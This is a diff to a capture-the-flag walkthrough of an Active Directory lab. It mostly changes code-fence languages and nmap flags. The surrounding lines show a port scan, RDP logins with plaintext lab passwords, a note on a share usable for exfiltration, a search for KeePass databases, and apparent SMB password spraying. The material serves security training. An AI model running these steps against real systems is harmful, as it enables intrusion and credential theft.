@@ -5,7 +5,7 @@
 Begin by scanning `TARGET_IP` with `nmap`.
 
 ```bash
-root@ip-ATTACKER_IP:~# nmap -sV -sC -p- TARGET_IP
+root@ip-ATTACKER_IP:~# nmap -sCV -p- TARGET_IP
 Starting Nmap 7.94SVN ( https://nmap.org ) at 
 Nmap scan report for ip-TARGET_IP.ec2.internal (TARGET_IP)
 Host is up (0.00038s latency).
@@ -109,7 +109,7 @@ svc.helpdesk
 
 Connect via `RDP` to the Windows machine, then open `PowerShell` and check privileges.
 
-```bash
+```powershell
 root@ip-ATTACKER_IP:~# xfreerdp /v:TARGET_IP /d:ctf.local /u:j.smith /p:'JSmith@IT2024' /dynamic-resolution
 
 PS C:\Users\j.smith> whoami /all
@@ -161,7 +161,7 @@ Kerberos support for Dynamic Access Control on this device has been disabled.
 
 Inspect the `Downloads` share information, which may be used for exfiltration. 
 
-```bash
+```powershell
 PS C:\Users\j.smith> Get-SmbShare -Name Downloads
 
 Name      ScopeName Path         Description
@@ -171,7 +171,7 @@ Downloads *         C:\Downloads File drop share
 
 Search for a `KeyPass` database and open it.
 
-```bash
+```powershell
 PS C:\Users\j.smith> Get-ChildItem -Path C:\Users\j.smith -Recurse -Filter *.kdbx -ErrorAction SilentlyContinue | Select-Object FullName
 
 FullName
@@ -236,7 +236,7 @@ SMB         TARGET_IP    445    DC01             [-] ctf.local\svc.helpdesk:Help
 
 Connect via `RDP` to the Windows machine, then open `PowerShell` and check privileges for `t.jones`.
 
-```bash
+```powershell
 root@ip-ATTACKER_IP:~# xfreerdp /v:TARGET_IP /d:ctf.local /u:t.jones /p:'Helpdesk01!' /dynamic-resolution
 
 PS C:\Users\t.jones> whoami /all
@@ -288,7 +288,7 @@ Kerberos support for Dynamic Access Control on this device has been disabled.
 
 Connect via `RDP` to the Windows machine, then open `PowerShell` and check privileges for `r.williams`.
 
-```bash
+```powershell
 root@ip-ATTACKER_IP:~# xfreerdp /v:TARGET_IP /d:ctf.local /u:r.williams /p:'Helpdesk01!' /dynamic-resolution
 
 PS C:\Users\r.williams.CTF> whoami /all
@@ -340,7 +340,7 @@ Kerberos support for Dynamic Access Control on this device has been disabled.
 
 For the three users so far, the privilege information is tabulated together below, although there are no differences.
 
-```bash
+```powershell
 User Name      Privilege Name                Description                    State
 ============== ============================= ============================== ========
 ctf\j.smith    SeMachineAccountPrivilege     Add workstations to domain     Disabled
